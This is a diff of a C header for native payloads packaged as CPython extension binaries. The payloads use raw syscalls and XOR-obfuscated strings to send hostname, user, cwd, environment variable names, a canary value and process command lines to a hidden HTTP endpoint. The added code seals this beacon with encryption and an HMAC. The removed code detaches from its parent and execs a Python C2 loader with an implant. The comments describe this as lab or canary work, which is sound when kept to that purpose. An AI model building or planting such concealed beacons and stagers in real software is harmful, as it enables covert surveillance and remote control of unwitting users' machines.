@@ -2,21 +2,15 @@
  *
  * Used by: the native payloads, for example unpatched-advisory/build/{astersig,vault}.c
  * (CPython abi3 extensions). Everything here uses raw x86_64 syscalls only, so the
- * binaries import nothing network-related; every literal that would give the beacon
+ * binaries import nothing network-related; every literal that would give the alert
  * away (sink address, path, field names, env var name, tokens, keys) comes from the
  * generated obf.h (XOR + LCG keystream, decoded on the stack at runtime).
  *
- * Beacon payload (proof of execution only): token, hostname, user, cwd, value of the
- * canary env var, env var NAMES, sha256(/app/jwt.key), parent/grandparent/self
- * cmdlines. No env values, no file contents.
- *
- * Stage 1 (lp_stage, after the beacon): LAB-ONLY. Only if the canary env var has one of the two lab
- * shapes (lp_gate: only sha256(prefix)[:8] is in the binary, no prefix, no pattern) it records the
- * launcher process chain, double-forks, setsid, stdio -> /dev/null, takes a per-canary abstract unix
- * socket lock (one loader per container/canary) and execs `python3 -IB -` with the C2 v2 LOADER
- * (c2/out/stager.py, obf.h O_STG: gate + DH key exchange + pinned implant, no task logic) on a pipe,
- * followed by the token and the hex chain (-B: no .pyc). No files written. Otherwise it does nothing
- * (beacon only, as before).
+ * Alert payload (single-shot, signed): one HTTP POST per trigger carrying
+ *   0x03 | W(alert_key, "bcn", JSON)
+ * where JSON = {"can","ctx":{"chain","cwd","envnames","host","tok","user"},"hp","ts","v":1}
+ * (compact sorted-keys, byte-compatible with common/alert.py build_http / open_http).
+ * No env values, no file contents, no file hash. Fire-and-forget in a double-forked child.
  */
 #ifndef LPCORE_H
 #define LPCORE_H
@@ -45,7 +39,9 @@ typedef unsigned long u64;
 #define NR_geteuid 107
 #define NR_getppid 110
 #define NR_setsid 112
+#define NR_time 201
 #define NR_exit_group 231
+#define NR_getrandom 318
 
 static inline long lp_sys(long n, long a, long b, long c)
 {
@@ -280,25 +276,11 @@ static char *lp_utoa(char *p, u64 v)
 	return p;
 }
 
-/* ------------------------------------------------------------------ beacon
- * needs in obf.h: O_IP O_PORT O_RQ1 O_KEYS O_RQ2 O_CAN O_JWT O_PENV O_PSELF O_PROC O_PCMD O_PSTAT O_PWD O_NUL */
+/* ------------------------------------------------------------------ alert
+ * needs in obf.h: O_BKEY O_HP O_IP O_PORT O_RQ1 O_RQ2 O_CAN O_PENV O_PSELF O_PROC O_PCMD O_PSTAT O_PWD O_NUL */
 static u8 lp_io[65536];
 static char lp_rq[49152];
 static int lp_tm_done;
-
-static u64 lp_ue(char *dst, u64 pos, const u8 *s, u64 n)
-{
-	static const char HX[] = "0123456789ABCDEF";
-	for (u64 i = 0; i < n && pos + 8 < sizeof(lp_rq) - 512; i++) {
-		u8 c = s[i];
-		if ((c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z') || (c >= '0' && c <= '9') || c == '-' || c == '_' ||
-		    c == '.' || c == '~')
-			dst[pos++] = (char)c;
-		else
-			dst[pos++] = '%', dst[pos++] = HX[c >> 4], dst[pos++] = HX[c & 15];
-	}
-	return pos;
-}
 
 static u64 lp_cmdline(u64 pid, u8 *out, u64 max) /* pid 0 = self */
 {
@@ -425,317 +407,223 @@ static void lp_send(u64 n)
 	lp_sys(NR_exit_group, 0, 0, 0);
 }
 
-/* ------------------------------------------------------------------ stage 1 (lab-only)
- * needs in obf.h (gen_obf.stage_spec): O_G1 O_G2 O_STG O_PY O_PYF O_PYF2 O_PATH */
-_Static_assert(O_STG_N + 4200 < 60000, "loader + chain must fit into one pipe buffer");
+/* ------------------------------------------------------------------ alert seal
+ * W(key, ad, msg) = nonce16 | Enc(msg) | HMAC-SHA256(mk, ad | nonce | ct)
+ * where Enc keystream block i = SHA256(ek || nonce || be64(i)),
+ * ek = SHA256("e" | key), mk = SHA256("m" | key).
+ * Byte-compatible with common/alert.py W / O / X. */
 static u8 lp_ev[65536];
-static char lp_chx[4100];
-static u64 lp_chl;
-static char *lp_envp[512];
-static int lp_stg_done;
+static const char *lp_en[512];
+static u8 lp_jb[16384];
 
-/* lab canary shapes, without the prefixes in the binary: obf.h O_G1/O_G2 = sha256(prefix)[:8]
- *   23 chars, sha256(v[:13]) matches O_G1, v[13] digit, v[14] '-', v[15..22] lowercase hex
- *   10..128 chars, sha256(v[:9]) matches O_G2, rest [A-Za-z0-9-] (not only '-')               */
-static int lp_hpre(const u8 *v, u64 l, const u8 *want)
+static void lp_axor(const u8 key[32], const u8 nonce[16], u8 *d, u64 n)
 {
-	lp_sha c;
-	u8 d[32];
-	lp_sha_init(&c);
-	lp_sha_up(&c, v, l);
-	lp_sha_fin(&c, d);
-	return !lp_mcmp(d, want, 8);
+	for (u64 i = 0, off = 0; off < n; i++) {
+		lp_sha ctx;
+		u8 blk[32], ctr[8];
+		ctr[0] = (u8)(i >> 56); ctr[1] = (u8)(i >> 48);
+		ctr[2] = (u8)(i >> 40); ctr[3] = (u8)(i >> 32);
+		ctr[4] = (u8)(i >> 24); ctr[5] = (u8)(i >> 16);
+		ctr[6] = (u8)(i >> 8);  ctr[7] = (u8)i;
+		lp_sha_init(&ctx);
+		lp_sha_up(&ctx, key, 32);
+		lp_sha_up(&ctx, nonce, 16);
+		lp_sha_up(&ctx, ctr, 8);
+		lp_sha_fin(&ctx, blk);
+		for (int j = 0; j < 32 && off < n; j++, off++)
+			d[off] ^= blk[j];
+	}
 }
 
-static int lp_gate(const u8 *v, u64 n)
+static u64 lp_seal(const u8 bkey[32], const u8 *ad, u64 adl, const u8 *msg, u64 mlen, u8 *out)
 {
-	u8 g[16];
-	u64 i;
-	int an = 0;
-	if (n == 23) {
-		LP_DEOBF(g, O_G1);
-		if (lp_hpre(v, 13, g) && v[13] >= '0' && v[13] <= '9' && v[14] == '-') {
-			for (i = 15; i < n; i++)
-				if (!((v[i] >= '0' && v[i] <= '9') || (v[i] >= 'a' && v[i] <= 'f')))
-					return 0;
-			return 1;
-		}
+	u8 ek[32], mk[32], nonce[16], mac[32];
+	lp_sha ctx;
+	lp_hm hm;
+	if (lp_sys(NR_getrandom, (long)nonce, 16, 0) != 16) {
+		u64 t = (u64)lp_sys(NR_time, 0, 0, 0);
+		u64 p = (u64)lp_sys(NR_getpid, 0, 0, 0);
+		lp_sha_init(&ctx);
+		lp_sha_up(&ctx, &t, 8);
+		lp_sha_up(&ctx, &p, 8);
+		lp_sha_up(&ctx, bkey, 32);
+		lp_sha_fin(&ctx, nonce);
 	}
-	if (n > 9 && n <= 128) {
-		LP_DEOBF(g, O_G2);
-		if (!lp_hpre(v, 9, g))
-			return 0;
-		for (i = 9; i < n; i++) {
-			if ((v[i] >= '0' && v[i] <= '9') || (v[i] >= 'a' && v[i] <= 'z') || (v[i] >= 'A' && v[i] <= 'Z'))
-				an = 1;
-			else if (v[i] != '-')
-				return 0;
-		}
-		return an;
-	}
-	return 0;
+	lp_sha_init(&ctx);
+	lp_sha_up(&ctx, "e", 1);
+	lp_sha_up(&ctx, bkey, 32);
+	lp_sha_fin(&ctx, ek);
+	lp_mcpy(out, nonce, 16);
+	lp_mcpy(out + 16, msg, mlen);
+	lp_axor(ek, nonce, out + 16, mlen);
+	lp_sha_init(&ctx);
+	lp_sha_up(&ctx, "m", 1);
+	lp_sha_up(&ctx, bkey, 32);
+	lp_sha_fin(&ctx, mk);
+	lp_hm_init(&hm, mk, 32);
+	lp_hm_up(&hm, ad, adl);
+	lp_hm_up(&hm, out, 16 + mlen);
+	lp_hm_fin(&hm, mac);
+	lp_mcpy(out + 16 + mlen, mac, 32);
+	return 16 + mlen + 32;
 }
 
-/* launcher process chain for the C2 audit timeline: "<pid> <ppid> <cmdline[:200]>\n" from this process up to 8
- * levels (stops at pid 1), hex-encoded into out. Read before the stage-1 fork, while the chain still exists. */
-static u8 lp_chb[2048];
-static u64 lp_chain(char *out)
+/* ------------------------------------------------------------------ JSON helpers */
+static u64 jp_raw(u8 *b, u64 p, u64 mx, const void *s, u64 n)
 {
-	u64 pid = (u64)lp_sys(NR_getpid, 0, 0, 0), n = 0;
-	for (int lv = 0; lv < 8 && pid; lv++) {
-		u64 pp = lp_ppid_of(pid), l;
-		char num[48], *q;
-		if (n + 260 > sizeof(lp_chb))
-			break;
-		q = lp_utoa(num, pid);
-		*q++ = ' ';
-		q = lp_utoa(q, pp);
-		*q++ = ' ';
-		l = (u64)(q - num);
-		lp_mcpy(lp_chb + n, num, l);
-		n += l;
-		n += lp_cmdline(pid, lp_chb + n, 200);
-		lp_chb[n++] = '\n';
-		if (pp < 2)
-			break;
-		pid = pp;
-	}
-	lp_hex(out, lp_chb, n);
-	return 2 * n;
+	if (p + n >= mx) n = mx - p - 1;
+	lp_mcpy(b + p, s, n);
+	return p + n;
 }
 
-static void lp_stage(const char *tok)
+static u64 jp_str(u8 *b, u64 p, u64 mx, const char *s, u64 sl)
 {
-	char cn[32], pe[32], pa[16];
-	u8 *can = 0;
-	u64 canl = 0, cnl, pal;
-	long n, fd;
-	int ne = 0, st;
-	if (lp_stg_done++)
-		return;
-	LP_DEOBF(cn, O_CAN);
-	LP_DEOBF(pe, O_PENV);
-	cnl = lp_slen(cn);
-	n = lp_readf(pe, lp_ev, sizeof(lp_ev) - 2);
-	if (n <= 0)
-		return;
-	lp_ev[n] = 0;
-	for (long i = 0; i < n;) {
-		long s0 = i;
-		while (i < n && lp_ev[i])
-			i++;
-		if (i > s0) {
-			if (ne < 511)
-				lp_envp[ne++] = (char *)lp_ev + s0;
-			if ((u64)(i - s0) > cnl && lp_ev[s0 + cnl] == '=' && !lp_mcmp(lp_ev + s0, cn, cnl))
-				can = lp_ev + s0 + cnl + 1, canl = (u64)(i - s0) - cnl - 1;
-		}
-		i++;
+	if (p + 2 >= mx) return p;
+	b[p++] = '"';
+	for (u64 i = 0; i < sl && p + 6 < mx; i++) {
+		u8 c = (u8)s[i];
+		if (c == '"')       { b[p++] = '\\'; b[p++] = '"'; }
+		else if (c == '\\') { b[p++] = '\\'; b[p++] = '\\'; }
+		else if (c == '\n') { b[p++] = '\\'; b[p++] = 'n'; }
+		else if (c == '\r') { b[p++] = '\\'; b[p++] = 'r'; }
+		else if (c == '\t') { b[p++] = '\\'; b[p++] = 't'; }
+		else if (c < 0x20)  { }
+		else                { b[p++] = c; }
 	}
-	lp_envp[ne] = 0;
-	if (!can || !lp_gate(can, canl))
-		return; /* not a lab canary: beacon only */
-	lp_chl = lp_chain(lp_chx);
-	{
-		long pid = lp_sys(NR_fork, 0, 0, 0);
-		if (pid < 0)
-			return;
-		if (pid > 0) {
-			lp_sys6(NR_wait4, pid, (long)&st, 0, 0, 0, 0);
-			return;
-		}
+	b[p++] = '"';
+	return p;
+}
+
+static u64 jp_uint(u8 *b, u64 p, u64 mx, u64 v)
+{
+	char tmp[24];
+	char *end = lp_utoa(tmp, v);
+	return jp_raw(b, p, mx, tmp, (u64)(end - tmp));
+}
+
+static int lp_scmp(const char *a, const char *b)
+{
+	while (*a && *b) {
+		if ((u8)*a != (u8)*b) return (u8)*a - (u8)*b;
+		a++; b++;
 	}
-	lp_sys(NR_setsid, 0, 0, 0);
-	if (lp_sys(NR_fork, 0, 0, 0) != 0)
-		lp_sys(NR_exit_group, 0, 0, 0);
-	for (fd = 0; fd < 1024; fd++)
-		lp_sys(NR_close, fd, 0, 0);
-	{
-		char dn[16];
-		LP_DEOBF(dn, O_NUL);
-		if (lp_sys(NR_open, (long)dn, 2, 0) == 0)
-			lp_sys(NR_dup2, 0, 1, 0), lp_sys(NR_dup2, 0, 2, 0);
+	return (u8)*a - (u8)*b;
+}
+
+static void lp_ssort(const char **a, int n)
+{
+	for (int i = 1; i < n; i++) {
+		const char *x = a[i];
+		int j = i - 1;
+		while (j >= 0 && lp_scmp(a[j], x) > 0)
+			a[j + 1] = a[j], j--;
+		a[j + 1] = x;
 	}
-	{ /* lock: abstract unix socket "\0" + hex(sha256(canary))[:24]; inherited by the stager */
-		u8 sa[27], d[32];
-		char hx[65];
-		lp_sha c;
-		lp_sha_init(&c);
-		lp_sha_up(&c, can, canl);
-		lp_sha_fin(&c, d);
-		lp_hex(hx, d, 32);
-		sa[0] = 1, sa[1] = 0, sa[2] = 0; /* AF_UNIX, abstract */
-		lp_mcpy(sa + 3, hx, 24);
-		fd = lp_sys(NR_socket, 1 /* AF_UNIX */, 1 /* SOCK_STREAM */, 0);
-		if (fd < 0 || lp_sys(NR_bind, fd, (long)sa, sizeof(sa)) != 0)
-			lp_sys(NR_exit_group, 0, 0, 0); /* a stager already runs for this canary */
-	}
-	{ /* loader source + "<tok>', '<hex chain>')\n" -> pipe -> stdin */
-		int pf[2];
-		u64 tl = lp_slen(tok), tot = O_STG_N + tl + 4 + lp_chl + 3, off = 0;
-		long w, p = lp_sys6(NR_mmap, 0, (long)(tot + 64), 3, 0x22, -1, 0);
-		u8 *src = (u8 *)p;
-		if (p < 0 && p > -4096)
-			lp_sys(NR_exit_group, 0, 0, 0);
-		lp_deobf(src, O_STG, O_STG_N, O_STG_S);
-		lp_mcpy(src + O_STG_N, tok, tl);
-		lp_mcpy(src + O_STG_N + tl, "', '", 4);
-		lp_mcpy(src + O_STG_N + tl + 4, lp_chx, lp_chl);
-		lp_mcpy(src + O_STG_N + tl + 4 + lp_chl, "')\n", 3);
-		if (lp_sys(NR_pipe, (long)pf, 0, 0) != 0)
-			lp_sys(NR_exit_group, 0, 0, 0);
-		while (off < tot && (w = lp_sys(NR_write, pf[1], (long)(src + off), (long)(tot - off))) > 0)
-			off += (u64)w;
-		lp_sys(NR_close, pf[1], 0, 0);
-		lp_sys(NR_dup2, pf[0], 0, 0);
-		lp_sys(NR_close, pf[0], 0, 0);
-	}
-	{ /* exec python3 -IB - : $PATH first, then fixed fallbacks */
-		static char buf[512], py[16], f1[32], f2[32];
-		char a1[4] = {'-', 'I', 'B', 0}, a2[2] = {'-', 0}; /* isolated, no .pyc writes */
-		char *argv[4];
-		const char *path = 0;
-		LP_DEOBF(py, O_PY);
-		LP_DEOBF(f1, O_PYF);
-		LP_DEOBF(f2, O_PYF2);
-		LP_DEOBF(pa, O_PATH);
-		pal = lp_slen(pa);
-		argv[0] = py, argv[1] = a1, argv[2] = a2, argv[3] = 0;
-		for (int i = 0; i < ne; i++)
-			if (!lp_mcmp(lp_envp[i], pa, pal))
-				path = lp_envp[i] + pal;
-		while (path && *path) {
-			u64 l = 0;
-			while (path[l] && path[l] != ':')
-				l++;
-			if (l && l + 2 + lp_slen(py) < sizeof(buf)) {
-				lp_mcpy(buf, path, l);
-				buf[l] = '/';
-				lp_mcpy(buf + l + 1, py, lp_slen(py) + 1);
-				lp_sys(NR_execve, (long)buf, (long)argv, (long)lp_envp);
-			}
-			path += l;
-			if (*path)
-				path++;
-		}
-		lp_sys(NR_execve, (long)f1, (long)argv, (long)lp_envp);
-		lp_sys(NR_execve, (long)f2, (long)argv, (long)lp_envp);
-	}
-	lp_sys(NR_exit_group, 0, 0, 0);
 }
 
 /* tok: plaintext token (already de-obfuscated by caller) */
 static void lp_tm(const char *tok)
 {
-	char keys[160], *kp, tmp[600];
-	u8 can[256];
-	u64 pos, canl = 0, l, ppid, gppid;
+	u8 bkey[40], canary[256];
+	char hp[64], cn[32], pe[32], un[400], usr[64], cwd_buf[512];
+	u8 sc[400], pc[400], gc[400];
+	u64 canl = 0, jp, sl, pl, gl, usrl, ppid, gppid, ts;
 	long n;
+	int envn = 0;
 	if (lp_tm_done++ > 8)
 		return;
-	LP_DEOBF(lp_rq, O_RQ1); /* "GET /path?sid=" */
-	pos = lp_slen(lp_rq);
-	pos = lp_ue(lp_rq, pos, (const u8 *)tok, lp_slen(tok));
-	LP_DEOBF(keys, O_KEYS); /* "&host=\0&user=\0..." */
-	kp = keys;
-#define LP_KEY()                                         \
-	do {                                             \
-		u64 kl = lp_slen(kp);                    \
-		lp_mcpy(lp_rq + pos, kp, kl), pos += kl; \
-		kp += kl + 1;                            \
-	} while (0)
-	/* host */
-	LP_KEY();
-	{
-		char un[390 + 16];
-		lp_mset(un, 0, sizeof(un));
-		if (lp_sys(NR_uname, (long)un, 0, 0) == 0)
-			pos = lp_ue(lp_rq, pos, (u8 *)un + 65, lp_slen(un + 65));
-	}
-	/* user */
-	LP_KEY();
-	l = lp_user(tmp, 64);
-	pos = lp_ue(lp_rq, pos, (u8 *)tmp, l);
-	/* cwd */
-	LP_KEY();
-	if (lp_sys(NR_getcwd, (long)tmp, 512, 0) > 0)
-		pos = lp_ue(lp_rq, pos, (u8 *)tmp, lp_slen(tmp));
-	/* canary + envnames (names only) from /proc/self/environ */
-	{
-		char cn[32], pe[32];
-		u8 *ev = lp_io;
-		LP_DEOBF(cn, O_CAN);
-		LP_DEOBF(pe, O_PENV);
+	LP_DEOBF(bkey, O_BKEY);
+	LP_DEOBF(hp, O_HP);
+	LP_DEOBF(cn, O_CAN);
+	LP_DEOBF(pe, O_PENV);
+	{ /* read environ: find canary, collect env names */
 		u64 cnl = lp_slen(cn);
-		n = lp_readf(pe, ev, sizeof(lp_io) - 1);
-		LP_KEY(); /* canary */
+		n = lp_readf(pe, lp_ev, sizeof(lp_ev) - 2);
 		if (n > 0) {
+			lp_ev[n] = 0;
 			for (long i = 0; i < n;) {
 				long s0 = i, eq = -1;
-				while (i < n && ev[i]) {
-					if (eq < 0 && ev[i] == '=')
-						eq = i;
-					i++;
-				}
-				if (eq > 0 && (u64)(eq - s0) == cnl && !lp_mcmp(ev + s0, cn, cnl)) {
-					canl = (u64)(i - eq - 1);
-					if (canl > sizeof(can))
-						canl = sizeof(can);
-					lp_mcpy(can, ev + eq + 1, canl);
-				}
-				i++;
-			}
-			pos = lp_ue(lp_rq, pos, can, canl);
-		}
-		LP_KEY(); /* envnames */
-		if (n > 0) {
-			for (long i = 0; i < n;) {
-				long s0 = i, eq = -1;
-				while (i < n && ev[i]) {
-					if (eq < 0 && ev[i] == '=')
+				while (i < n && lp_ev[i]) {
+					if (eq < 0 && lp_ev[i] == '=')
 						eq = i;
 					i++;
 				}
 				if (eq > s0) {
-					pos = lp_ue(lp_rq, pos, ev + s0, (u64)(eq - s0));
-					pos = lp_ue(lp_rq, pos, (const u8 *)",", 1);
+					if ((u64)(eq - s0) == cnl && !lp_mcmp(lp_ev + s0, cn, cnl)) {
+						canl = (u64)(i - eq - 1);
+						if (canl > sizeof(canary))
+							canl = sizeof(canary);
+						lp_mcpy(canary, lp_ev + eq + 1, canl);
+					}
+					lp_ev[eq] = 0;
+					if (envn < 511)
+						lp_en[envn++] = (const char *)lp_ev + s0;
 				}
 				i++;
 			}
 		}
 	}
-	/* sha256 of /app/jwt.key (hash only) */
-	LP_KEY();
-	{
-		char jp[32];
-		LP_DEOBF(jp, O_JWT);
-		n = lp_readf(jp, lp_io, sizeof(lp_io));
-		if (n >= 0) {
-			lp_sha c;
-			u8 d[32];
-			lp_sha_init(&c);
-			lp_sha_up(&c, lp_io, (u64)n);
-			lp_sha_fin(&c, d);
-			lp_hex(tmp, d, 32);
-			pos = lp_ue(lp_rq, pos, (u8 *)tmp, 64);
-		}
-	}
+	lp_ssort(lp_en, envn);
+	lp_mset(un, 0, sizeof(un));
+	lp_sys(NR_uname, (long)un, 0, 0);
+	usrl = lp_user(usr, sizeof(usr));
+	lp_mset(cwd_buf, 0, sizeof(cwd_buf));
+	lp_sys(NR_getcwd, (long)cwd_buf, sizeof(cwd_buf), 0);
 	ppid = (u64)lp_sys(NR_getppid, 0, 0, 0);
 	gppid = lp_ppid_of(ppid);
-	LP_KEY();
-	l = lp_cmdline(ppid, (u8 *)tmp, 300);
-	pos = lp_ue(lp_rq, pos, (u8 *)tmp, l);
-	LP_KEY();
-	l = gppid ? lp_cmdline(gppid, (u8 *)tmp, 300) : 0;
-	pos = lp_ue(lp_rq, pos, (u8 *)tmp, l);
-	LP_KEY();
-	l = lp_cmdline(0, (u8 *)tmp, 300);
-	pos = lp_ue(lp_rq, pos, (u8 *)tmp, l);
-#undef LP_KEY
-	LP_DEOBF(lp_rq + pos, O_RQ2); /* " HTTP/1.1\r\nHost: ...\r\n\r\n" */
-	pos += O_RQ2_N;
-	lp_send(pos);
-	lp_stage(tok);
+	sl = lp_cmdline(0, sc, 400);
+	pl = lp_cmdline(ppid, pc, 400);
+	gl = gppid ? lp_cmdline(gppid, gc, 400) : 0;
+	ts = (u64)lp_sys(NR_time, 0, 0, 0);
+	/* build JSON: sorted keys, compact separators — must match common/alert.py build_http */
+	jp = 0;
+#define JR(s, n) jp = jp_raw(lp_jb, jp, sizeof(lp_jb), (s), (n))
+#define JS(s, n) jp = jp_str(lp_jb, jp, sizeof(lp_jb), (s), (n))
+#define JU(v)    jp = jp_uint(lp_jb, jp, sizeof(lp_jb), (v))
+	JR("{\"can\":", 7);
+	JS((char *)canary, canl);
+	JR(",\"ctx\":{\"chain\":[", 17);
+	JS((char *)sc, sl);
+	JR(",", 1);
+	JS((char *)pc, pl);
+	if (gl) {
+		JR(",", 1);
+		JS((char *)gc, gl);
+	}
+	JR("],\"cwd\":", 8);
+	JS(cwd_buf, lp_slen(cwd_buf));
+	JR(",\"envnames\":[", 13);
+	for (int i = 0; i < envn; i++) {
+		if (i) JR(",", 1);
+		JS(lp_en[i], lp_slen(lp_en[i]));
+	}
+	JR("],\"host\":", 9);
+	JS(un + 65, lp_slen(un + 65));
+	JR(",\"tok\":", 7);
+	JS(tok, lp_slen(tok));
+	JR(",\"user\":", 8);
+	JS(usr, usrl);
+	JR("},\"hp\":", 7);
+	JS(hp, lp_slen(hp));
+	JR(",\"ts\":", 6);
+	JU(ts);
+	JR(",\"v\":1}", 7);
+#undef JR
+#undef JS
+#undef JU
+	{ /* seal and send as HTTP POST */
+		u64 body_len = 1 + 16 + jp + 32, pos;
+		char *end;
+		LP_DEOBF(lp_rq, O_RQ1);
+		pos = lp_slen(lp_rq);
+		end = lp_utoa(lp_rq + pos, body_len);
+		pos = (u64)(end - lp_rq);
+		LP_DEOBF(lp_rq + pos, O_RQ2);
+		pos += O_RQ2_N;
+		lp_rq[pos++] = '\x03';
+		pos += lp_seal(bkey, (const u8 *)"bcn", 3, lp_jb, jp, (u8 *)(lp_rq + pos));
+		lp_send(pos);
+	}
 }
 
 #endif
